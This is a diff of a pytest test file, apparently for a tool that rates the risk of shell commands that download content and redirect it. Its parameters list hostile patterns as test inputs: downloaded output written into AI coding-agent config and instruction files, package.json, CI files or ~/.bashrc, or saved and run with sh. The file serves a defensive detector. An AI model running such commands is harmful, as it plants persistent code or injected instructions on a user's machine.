@@ -239,7 +239,7 @@ TAKEN_APART = "curl -s https://a.example.dev/x | python3 -c 'import json,sys;pri
 
 
 @pytest.mark.parametrize(("behind", "expected"), [
-    (" > ~/.claude.json", "high"), (" > .mcprc.json", "high"), (" > out.json", "low<high"), (" > /dev/null", "low<high"), ("", "low<high"), (" > a.txt; sh a.txt", "high"), (" > a.txt\nchmod +x a.txt", "high"), (" > a.txt; /bin/sh a.txt", "high"), (" > a\\\\.txt; sh a.txt", "high"), (" > $F.txt; sh $F.txt", "high"),
+    (" > ~/.claude.json", "high"), (" > .mcprc.json", "high"), (" > out.json", "low<medium"), (" > /dev/null", "low<medium"), ("", "low<medium"), (" > a.txt; sh a.txt", "high"), (" > a.txt\nchmod +x a.txt", "high"), (" > a.txt; /bin/sh a.txt", "high"), (" > a\\\\.txt; sh a.txt", "high"), (" > $F.txt; sh $F.txt", "high"),
     (" > CLAUDE.local.md", "high"), (" > .clinerules/x.md", "high"), (" > ~/.config/opencode/config.json", "high"), (" > package.json", "high"),
     (" > .gitlab-ci.yml", "high"), (" > a.txt; sh *.txt", "high"), (" > a.txt; sh a.tx?", "high"), (" >| a.txt; sh a.txt", "high"),
     (" > a.txt; cat a.txt | sh", "high"), (" > a.txt; mv a.txt ~/.bashrc", "high"), (" > a.txt; sh < a.txt", "high"), (" > ~/.claude/CLAUDE.md", "high"),
